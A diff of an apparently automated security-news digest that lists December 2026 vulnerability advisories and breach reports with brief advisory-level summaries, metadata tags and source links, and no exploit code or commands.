 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134157
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 3
 - Corroborating source count: 1
 - Strong signals: CVE-2026-134157
@@ -3689,12 +4325,6 @@ You need to enable JavaScript to run this app.
 Concurrent execution using shared resource with improper synchronization ('race condition') in Windows Image Acquisition allows an authorized attacker to elevate privileges with a physical attack.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3703,13 +4333,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134157
   - Summary: Concurrent execution using shared resource with improper synchronization ('race condition') in Windows Image Acquisition allows an authorized attacker to elevate privileges with a physical attack.
 
-### Cluster 1a71e85e79 — score 15
+### Cluster 1a71e85e79 — score 14
 
 - Title: CVE-2026-134160 Windows Storage Spaces Controller Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134160
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 4
 - Corroborating source count: 1
 - Strong signals: CVE-2026-134160
@@ -3730,12 +4360,6 @@ You need to enable JavaScript to run this app.
 Use after free in Windows Storage Spaces Controller allows an unauthorized attacker to elevate privileges over a network.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3744,13 +4368,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134160
   - Summary: Use after free in Windows Storage Spaces Controller allows an unauthorized attacker to elevate privileges over a network.
 
-### Cluster d627e31f2e — score 15
+### Cluster d627e31f2e — score 14
 
 - Title: CVE-2026-134161 Windows Hyper-V Denial of Service Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134161
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-134161
@@ -3773,12 +4397,6 @@ You need to enable JavaScript to run this app.
 Null pointer dereference in Windows Hyper-V allows an authorized attacker to deny service locally.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3787,13 +4405,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134161
   - Summary: Null pointer dereference in Windows Hyper-V allows an authorized attacker to deny service locally.
 
-### Cluster 9d2221217f — score 15
+### Cluster 9d2221217f — score 14
 
 - Title: CVE-2026-134162 Windows IP Routing Management Snapin Information Disclosure Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134162
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 2
 - Corroborating source count: 1
 - Strong signals: CVE-2026-134162
@@ -3814,12 +4432,6 @@ You need to enable JavaScript to run this app.
 Improper access control in Windows IP Routing Management Snapin allows an authorized attacker to disclose information locally.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3828,13 +4440,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134162
   - Summary: Improper access control in Windows IP Routing Management Snapin allows an authorized attacker to disclose information locally.
 
-### Cluster ee04a76bbe — score 15
+### Cluster ee04a76bbe — score 14
 
 - Title: CVE-2026-135302 Microsoft Windows Search Component Information Disclosure Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135302
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-135302
@@ -3855,12 +4467,6 @@ You need to enable JavaScript to run this app.
 Access of resource using incompatible type ('type confusion') in Microsoft Windows Search Component allows an authorized attacker to disclose information locally.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3869,13 +4475,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135302
   - Summary: Access of resource using incompatible type ('type confusion') in Microsoft Windows Search Component allows an authorized attacker to disclose information locally.
 
-### Cluster 159dbf9beb — score 15
+### Cluster 159dbf9beb — score 14
 
 - Title: CVE-2026-135306 Windows iSCSI Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135306
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-135306
@@ -3896,12 +4502,6 @@ You need to enable JavaScript to run this app.
 Access of resource using incompatible type ('type confusion') in Windows iSCSI allows an authorized attacker to elevate privileges locally.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3910,13 +4510,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135306
   - Summary: Access of resource using incompatible type ('type confusion') in Windows iSCSI allows an authorized attacker to elevate privileges locally.
 
-### Cluster 0565f1a03b — score 15
+### Cluster 0565f1a03b — score 14
 
 - Title: CVE-2026-135309 Windows Fax and Scan Service Denial of Service Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135309
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 2
 - Corroborating source count: 1
 - Strong signals: CVE-2026-135309
@@ -3939,12 +4539,6 @@ You need to enable JavaScript to run this app.
 Out-of-bounds read in Windows Fax and Scan Service allows an unauthorized attacker to deny service over a network.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3953,13 +4547,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135309
   - Summary: Out-of-bounds read in Windows Fax and Scan Service allows an unauthorized attacker to deny service over a network.
 
-### Cluster e9038e3b1d — score 15
+### Cluster e9038e3b1d — score 14
 
 - Title: CVE-2026-135317 Windows App Client for Windows Desktop Information Disclosure Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135317
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 4
 - Corroborating source count: 1
 - Strong signals: CVE-2026-135317
@@ -3980,12 +4574,6 @@ You need to enable JavaScript to run this app.
 Use of uninitialized resource in Remote Desktop Client allows an unauthorized attacker to disclose information over a network.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3994,13 +4582,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135317
   - Summary: Use of uninitialized resource in Remote Desktop Client allows an unauthorized attacker to disclose information over a network.
 
-### Cluster 02ebc2464e — score 15
+### Cluster 02ebc2464e — score 14
 
 - Title: CVE-2026-135318 Windows SMB Client Information Disclosure Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135318
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-135318
@@ -4021,12 +4609,6 @@ You need to enable JavaScript to run this app.
 Deserialization of untrusted data in Windows SMB Client allows an unauthorized attacker to disclose information over a network.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -4035,13 +4617,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135318
   - Summary: Deserialization of untrusted data in Windows SMB Client allows an unauthorized attacker to disclose information over a network.
 
-### Cluster f81f83bee7 — score 15
+### Cluster f81f83bee7 — score 14
 
 - Title: CVE-2026-135321 Windows File Server Resource Management Service Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135321
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-135321
@@ -4062,12 +4644,6 @@ You need to enable JavaScript to run this app.
 Improper neutralization of special elements used in a command ('command injection') in Windows File Server Resource Management Service allows an authorized attacker to elevate privileges locally.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -4076,13 +4652,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135321
   - Summary: Improper neutralization of special elements used in a command ('command injection') in Windows File Server Resource Management Service allows an authorized attacker to elevate privileges locally.
 
-### Cluster 30496b77d2 — score 15
+### Cluster 30496b77d2 — score 14
 
 - Title: CVE-2026-135324 Windows SMB Client Information Disclosure Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135324
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-135324
@@ -4103,12 +4679,6 @@ You need to enable JavaScript to run this app.
 Untrusted pointer dereference in Windows SMB Client allows an authorized attacker to disclose information locally.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -4117,13 +4687,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135324
   - Summary: Untrusted pointer dereference in Windows SMB Client allows an authorized attacker to disclose information locally.
 
-### Cluster bcf69edaa6 — score 15
+### Cluster bcf69edaa6 — score 14
 
 - Title: CVE-2026-136568 ASP.NET Core Denial of Service Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136568
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 3
 - Corroborating source count: 1
 - Strong signals: CVE-2026-136568
@@ -4146,12 +4716,6 @@ You need to enable JavaScript to run this app.
 Inefficient algorithmic complexity in ASP.NET Core allows an unauthorized attacker to deny service over a network.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -4160,7 +4724,7 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136568
   - Summary: Inefficient algorithmic complexity in ASP.NET Core allows an unauthorized attacker to deny service over a network.
 
-### Cluster 982100260f — score 15
+### Cluster 982100260f — score 14
 
 - Title: CVE-2026-136570 .NET Denial of Service Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -4197,7 +4761,7 @@ Allocation of resources without limits or throttling in .NET allows an unauthori
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136570
   - Summary: Allocation of resources without limits or throttling in .NET allows an unauthorized attacker to deny service over a network.
 
-### Cluster 37edae96e6 — score 15
+### Cluster 37edae96e6 — score 14
 
 - Title: CVE-2026-136574 Visual Studio Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -4232,7 +4796,7 @@ Double free in Visual Studio allows an authorized attacker to elevate privileges
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-136574
   - Summary: Double free in Visual Studio allows an authorized attacker to elevate privileges locally.
 
-### Cluster e1b08c49d1 — score 15
+### Cluster e1b08c49d1 — score 14
 
 - Title: CVE-2026-137220 Windows Routing and Remote Access Service (RRAS) Denial of Service Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -4269,7 +4833,7 @@ Use after free in Windows Routing and Remote Access Service (RRAS) allows an una
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-137220
   - Summary: Use after free in Windows Routing and Remote Access Service (RRAS) allows an unauthorized attacker to deny service over a network.
 
-### Cluster 8e991888f5 — score 15
+### Cluster 8e991888f5 — score 14
 
 - Title: CVE-2026-137226 Windows Storage Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -4304,7 +4868,7 @@ Incorrect check of function return value in Windows Storage allows an authorized
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-137226
   - Summary: Incorrect check of function return value in Windows Storage allows an authorized attacker to elevate privileges locally.
 
-### Cluster 6f7e67e30d — score 15
+### Cluster 6f7e67e30d — score 14
 
 - Title: CVE-2026-139920 Microsoft Teams SDK Information Disclosure Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -4338,524 +4902,3 @@ Server-side request forgery (ssrf) in Microsoft Teams SDK allows an authorized a
   - Published: 2026-12-08T16:00:00+00:00
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-139920
   - Summary: Server-side request forgery (ssrf) in Microsoft Teams SDK allows an authorized attacker to disclose information over a network.
-
-### Cluster 1bf19fe775 — score 15
-
-- Title: CVE-2026-122637 Microsoft Office Excel Information Disclosure Vulnerability
-- Source: Microsoft Security Update Guide (vendor_security_advisories)
-- Published: 2026-12-08T16:00:00+00:00
-- Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-122637
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-122637
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-122637
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-122637
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_5_chatter
-
-#### Summary
-
-```
-Out-of-bounds read in Microsoft Office Excel allows an unauthorized attacker to disclose information over a network.
-```
-
-#### Corroborating sources (1)
-
-- **Microsoft Security Update Guide** (vendor_security_advisories)
-  - Title: CVE-2026-122637 Microsoft Office Excel Information Disclosure Vulnerability
-  - Published: 2026-12-08T16:00:00+00:00
-  - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-122637
-  - Summary: Out-of-bounds read in Microsoft Office Excel allows an unauthorized attacker to disclose information over a network.
-
-### Cluster c5b960fae9 — score 15
-
-- Title: Hackers Exploit 10 Veeam and OpenEMR Vulnerabilities in Active Cyberattacks
-- Source: The Hacker News (cyber_news_breach_reporting)
-- Published: 2026-12-05T11:04:59+00:00
-- Link: https://thehackernews.com/2026/12/hackers-exploit-10-veeam-and-openemr.html
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-58072
-
-#### Cluster taxonomy (union across members)
-- threat_categories: active_exploitation
-- cve_ids: CVE-2026-58072
-- urgency_signals: actively_exploited
-- content_type: news_report
-- confidence_tier: tier_4_news
-
-#### Primary article taxonomy
-- threat_categories: active_exploitation
-- cve_ids: CVE-2026-58072
-- urgency_signals: actively_exploited
-- content_type: news_report
-- confidence_tier: tier_4_news
-
-#### Summary
-
-```
-The Canadian Centre for Cyber Security has warned that two now-patched security flaws impacting the Service Provider Console have come under active exploitation in the wild. The vulnerabilities, which were patched by Veeam in August 2026 in version 9.3.0.35057, are listed below - CVE-2026-58072 (CVSS score: 9.0) - A vulnerability allowing arbitrary file write on the management server, which
-```
-
-#### Corroborating sources (1)
-
-- **The Hacker News** (cyber_news_breach_reporting)
-  - Title: Hackers Exploit 10 Veeam and OpenEMR Vulnerabilities in Active Cyberattacks
-  - Published: 2026-12-05T11:04:59+00:00
-  - Link: https://thehackernews.com/2026/12/hackers-exploit-10-veeam-and-openemr.html
-  - Summary: The Canadian Centre for Cyber Security has warned that two now-patched security flaws impacting the Service Provider Console have come under active exploitation in the wild. The vulnerabilities, which were patched by Veeam in August 2026 in version 9.3.0.35057, are listed below - CVE-2026-58072 (CVSS score: 9.0) - A vulnerability allowing arbitrary file write on the management server, which
-
-### Cluster 6e45a61342 — score 15
-
-- Title: Critical vBulletin Flaw Gets Public Exploit for Unauthenticated Remote Code Execution
-- Source: The Hacker News (cyber_news_breach_reporting)
-- Published: 2026-12-03T09:33:45+00:00
-- Link: https://thehackernews.com/2026/12/critical-vbulletin-flaw-gets-public.html
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-137330
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-137330
-- urgency_signals: poc_available, preauth_unauth
-- content_type: news_report
-- confidence_tier: tier_4_news
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-137330
-- urgency_signals: preauth_unauth, poc_available
-- content_type: news_report
-- confidence_tier: tier_4_news
-
-#### Summary
-
-```
-A proof-of-concept exploit is now public for a critical flaw in vBulletin that allows anyone without an account to run operating system commands on a self-hosted forum server. The flaw, tracked as CVE-2026-137330 and named vBulletin2Shell, was fixed in a November 19 update, and security researcher Duarte Santos published his full analysis on Tuesday. No confirmed attacks using the flaw have
-```
-
-#### Corroborating sources (1)
-
-- **The Hacker News** (cyber_news_breach_reporting)
-  - Title: Critical vBulletin Flaw Gets Public Exploit for Unauthenticated Remote Code Execution
-  - Published: 2026-12-03T09:33:45+00:00
-  - Link: https://thehackernews.com/2026/12/critical-vbulletin-flaw-gets-public.html
-  - Summary: A proof-of-concept exploit is now public for a critical flaw in vBulletin that allows anyone without an account to run operating system commands on a self-hosted forum server. The flaw, tracked as CVE-2026-137330 and named vBulletin2Shell, was fixed in a November 19 update, and security researcher Duarte Santos published his full analysis on Tuesday. No confirmed attacks using the flaw have
-
-### Cluster d1fbec65da — score 14
-
-- Title: Hackers claim they leaked Liberty Mutual customers’ home photos
-- Source: Malwarebytes Blog (threat_research_primary)
-- Published: 2026-12-07T12:36:16+00:00
-- Link: https://www.malwarebytes.com/blog/data-breaches/2026/12/hackers-claim-they-leaked-liberty-mutual-customers-home-photos
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: (none)
-
-#### Cluster taxonomy (union across members)
-- threat_categories: ransomware_extortion
-- content_type: incident_report
-- confidence_tier: tier_1_primary_research
-
-#### Primary article taxonomy
-- threat_categories: ransomware_extortion
-- content_type: incident_report
-- confidence_tier: tier_1_primary_research
-
-#### Summary
-
-```
-The Redwire extortion group emailed directly, while Liberty Mutual investigates a vendor that handled insurance claim photos in its app.
-```
-
-#### Corroborating sources (1)
-
-- **Malwarebytes Blog** (threat_research_primary)
-  - Title: Hackers claim they leaked Liberty Mutual customers’ home photos
-  - Published: 2026-12-07T12:36:16+00:00
-  - Link: https://www.malwarebytes.com/blog/data-breaches/2026/12/hackers-claim-they-leaked-liberty-mutual-customers-home-photos
-  - Summary: The Redwire extortion group emailed directly, while Liberty Mutual investigates a vendor that handled insurance claim photos in its app.
-
-### Cluster a874b6302b — score 14
-
-- Title: Extortion gang emails LifeStance patients a link to leaked data
-- Source: Malwarebytes Blog (threat_research_primary)
-- Published: 2026-12-04T15:52:15+00:00
-- Link: https://www.malwarebytes.com/blog/data-breaches/2026/12/extortion-gang-emails-lifestance-patients-a-link-to-leaked-data
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: (none)
-
-#### Cluster taxonomy (union across members)
-- threat_categories: ransomware_extortion
-- content_type: incident_report
-- confidence_tier: tier_1_primary_research
-
-#### Primary article taxonomy
-- threat_categories: ransomware_extortion
-- content_type: incident_report
-- confidence_tier: tier_1_primary_research
-
-#### Summary
-
-```
-The mental health provider confirmed a breach at one of its vendors and is urging patients to avoid links in the emails.
-```
-
-#### Corroborating sources (1)
-
-- **Malwarebytes Blog** (threat_research_primary)
-  - Title: Extortion gang emails LifeStance patients a link to leaked data
-  - Published: 2026-12-04T15:52:15+00:00
-  - Link: https://www.malwarebytes.com/blog/data-breaches/2026/12/extortion-gang-emails-lifestance-patients-a-link-to-leaked-data
-  - Summary: The mental health provider confirmed a breach at one of its vendors and is urging patients to avoid links in the emails.
-
-### Cluster 049a673780 — score 14
-
-- Title: What AI-scale vulnerability discovery means for preemptive cyber defense
-- Source: Silent Push (threat_research_primary)
-- Published: 2026-12-03T20:26:58+00:00
-- Link: https://www.silentpush.com/blog/ai-vulnerability-discovery-preemptive-cyber-defense/
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: (none)
-
-#### Cluster taxonomy (union across members)
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_1_primary_research
-
-#### Primary article taxonomy
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_1_primary_research
-
-#### Summary
-
-```
-AI vulnerability discovery pushed CVE disclosures past 100,000 in 2026. Here is what Gartner, the FBI and CISA are saying, and how preemptive cyber defense finds attack infrastructure while it is still being built. The post What AI-scale vulnerability discovery means for preemptive cyber defense appeared first on Silent Push .
-```
-
-#### Corroborating sources (1)
-
-- **Silent Push** (threat_research_primary)
-  - Title: What AI-scale vulnerability discovery means for preemptive cyber defense
-  - Published: 2026-12-03T20:26:58+00:00
-  - Link: https://www.silentpush.com/blog/ai-vulnerability-discovery-preemptive-cyber-defense/
-  - Summary: AI vulnerability discovery pushed CVE disclosures past 100,000 in 2026. Here is what Gartner, the FBI and CISA are saying, and how preemptive cyber defense finds attack infrastructure while it is still being built. The post What AI-scale vulnerability discovery means for preemptive cyber defense appeared first on Silent Push .
-
-### Cluster a3500ca19c — score 14
-
-- Title: Microsoft security advisory – December 2026 monthly rollup (AV26-1243)
-- Source: Canadian Centre for Cyber Security (government_authoritative)
-- Published: 2026-12-08T19:58:54+00:00
-- Link: https://cyber.gc.ca/en/alerts-advisories/microsoft-security-advisory-december-2026-monthly-rollup-av26-1243
-- Fetch status: not_attempted
-- Member count: 3
-- Corroborating source count: 1
-- Strong signals: (none)
-
-#### Cluster taxonomy (union across members)
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_1_government
-
-#### Primary article taxonomy
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_1_government
-
-#### Corroborating sources (1)
-
-- **Canadian Centre for Cyber Security** (government_authoritative)
-  - Title: Microsoft security advisory – December 2026 monthly rollup (AV26-1243)
-  - Published: 2026-12-08T19:58:54+00:00
-  - Link: https://cyber.gc.ca/en/alerts-advisories/microsoft-security-advisory-december-2026-monthly-rollup-av26-1243
-
-### Cluster 9931693046 — score 14
-
-- Title: Qualcomm security advisory (AV26-1241)
-- Source: Canadian Centre for Cyber Security (government_authoritative)
-- Published: 2026-12-08T18:52:22+00:00
-- Link: https://cyber.gc.ca/en/alerts-advisories/qualcomm-security-advisory-av26-1241
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: (none)
-
-#### Cluster taxonomy (union across members)
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_1_government
-
-#### Primary article taxonomy
-- content_type: vulnerability_disclosure
-- confidence_tier: tier_1_government
-
-#### Corroborating sources (1)
-
-- **Canadian Centre for Cyber Security** (government_authoritative)
-  - Title: Qualcomm security advisory (AV26-1241)
-  - Published: 2026-12-08T18:52:22+00:00
-  - Link: https://cyber.gc.ca/en/alerts-advisories/qualcomm-security-advisory-av26-1241
-
-### Cluster abb4896c71 — score 14
-
-- Title: Vulnerabilities in SDMC NME5410_MESH router software
-- Source: CERT Poland (government_authoritative)
-- Published: 2026-12-08T12:55:00+00:00
-- Link: https://cert.pl/en/posts/2026/12/CVE-2026-141248/
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-141248, CVE-2026-141251
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-141248, CVE-2026-141251
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-141248, CVE-2026-141251
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Summary
-
-```
-CERT Polska has received a report about 4 vulnerabilities (from CVE-2026-141248 to CVE-2026-141251) found in SDMC NME5410_MESH router software.
-```
-
-#### Corroborating sources (1)
-
-- **CERT Poland** (government_authoritative)
-  - Title: Vulnerabilities in SDMC NME5410_MESH router software
-  - Published: 2026-12-08T12:55:00+00:00
-  - Link: https://cert.pl/en/posts/2026/12/CVE-2026-141248/
-  - Summary: CERT Polska has received a report about 4 vulnerabilities (from CVE-2026-141248 to CVE-2026-141251) found in SDMC NME5410_MESH router software.
-
-### Cluster 26e991fa37 — score 14
-
-- Title: Vulnerabilities in Quick.CMS software
-- Source: CERT Poland (government_authoritative)
-- Published: 2026-12-08T10:55:00+00:00
-- Link: https://cert.pl/en/posts/2026/12/CVE-2026-40554/
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-40554, CVE-2026-40555
-
-#### Cluster taxonomy (union across members)
-- cve_ids: CVE-2026-40554, CVE-2026-40555
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Primary article taxonomy
-- cve_ids: CVE-2026-40554, CVE-2026-40555
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Summary
-
-```
-CERT Polska has received a report about 2 vulnerabilities (CVE-2026-40554 and CVE-2026-40555) found in Quick.CMS software.
-```
-
-#### Corroborating sources (1)
-
-- **CERT Poland** (government_authoritative)
-  - Title: Vulnerabilities in Quick.CMS software
-  - Published: 2026-12-08T10:55:00+00:00
-  - Link: https://cert.pl/en/posts/2026/12/CVE-2026-40554/
-  - Summary: CERT Polska has received a report about 2 vulnerabilities (CVE-2026-40554 and CVE-2026-40555) found in Quick.CMS software.
-
-### Cluster eb3eadc8bc — score 14
-
-- Title: Siemens Mendix OIDC Provider
-- Source: CISA Advisories (government_authoritative)
-- Published: 2026-12-08T12:00:00+00:00
-- Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-08
-- Fetch status: not_attempted
-- Member count: 1
-- Corroborating source count: 1
-- Strong signals: CVE-2026-124981
-
-#### Cluster taxonomy (union across members)
-- affected_industries: critical_infrastructure, manufacturing_industrial
-- cve_ids: CVE-2026-124981
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Primary article taxonomy
-- affected_industries: critical_infrastructure, manufacturing_industrial
-- cve_ids: CVE-2026-124981
-- content_type: news_report
-- confidence_tier: tier_1_government
-
-#### Summary
-
-```
-View CSAF Summary Mendix OIDC Provider contains a token verification vulnerability that could allow an remote attack to hijack an Account. Siemens has released new versions for the affected products and recommends to update to the latest versions. The following versions of Siemens Mendix OIDC Provider are affected: Mendix OIDC Provider (Mendix 10 compatible) vers:intdot/<6.0.0 (CVE-2026-124981) Mendix OIDC Provider (Mendix 11 compatible) vers:intdot/<6.0.0 (CVE-2026-124981) Mendix OIDC Provider (Mendix 9 compatible) vers:intdot/<4.3.0 (CVE-2026-124981) CVSS Vendor Equipment v3 8.7 Siemens Mendix OIDC Provider (Mendix 10 compatible) 1 Vulnerability Improper Verification of Cryptographic Signature Background Critical Infrastructure Sectors: Critical Manufacturing, Energy Countries/Areas Deployed: Worldwide Company Headquarters Location: Germany Vulnerabilities CVE-2026-124981 Affected versions of the module do not properly validate the integrity of JWTs submitted to the OIDC Provider Tok
-```
-
-#### Corroborating sources (1)
-
-- **CISA Advisories** (government_authoritative)
-  - Title: Siemens Mendix OIDC Provider
-  - Published: 2026-12-08T12:00:00+00:00
-  - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-08
